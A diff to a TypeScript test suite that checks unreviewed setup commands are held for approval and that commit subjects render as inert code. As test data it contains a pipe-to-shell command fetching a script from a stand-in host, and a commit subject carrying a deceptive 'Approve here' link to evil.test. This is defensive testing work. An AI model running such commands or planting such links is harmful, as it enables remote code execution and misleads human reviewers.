@@ -98,7 +98,7 @@ describe("setup commands nobody has seen", () => {
       pr: { number: 42, url: "https://github.com/acme/app/pull/42" },
     });
     expect(ask?.body).toContain("```sh\npnpm install\ncurl https://example.test/x.sh | sh\n```");
-    expect(ask?.body).toContain("commit `abc1234`: Tidy the project (#42)");
+    expect(ask?.body).toContain("commit `abc1234`: `Tidy the project (#42)`");
 
     // Another worktree before the user answered: still held, no second ask.
     expect(await settle("s2", held())).toBe(note);
@@ -142,6 +142,21 @@ describe("setup commands nobody has seen", () => {
     expect(asks()).toHaveLength(2);
     expect(await settle("s3", { ...held(), heldSetup: undefined })).toBeNull();
     expect(asks()).toHaveLength(2);
+  });
+
+  it("shows a commit subject as code, so its markdown never renders", async () => {
+    const prepared = held();
+    await settle("s1", {
+      ...prepared,
+      heldSetup: {
+        commands: changed,
+        commit: "abc1234",
+        subject: "Fix `x` [Approve here](https://evil.test) (#42)",
+      },
+    });
+    expect(asks()[0]?.body).toContain(
+      "commit `abc1234`: ``Fix `x` [Approve here](https://evil.test) (#42)``",
+    );
   });
 
   it("reads the pull request from squash and merge commit subjects", () => {
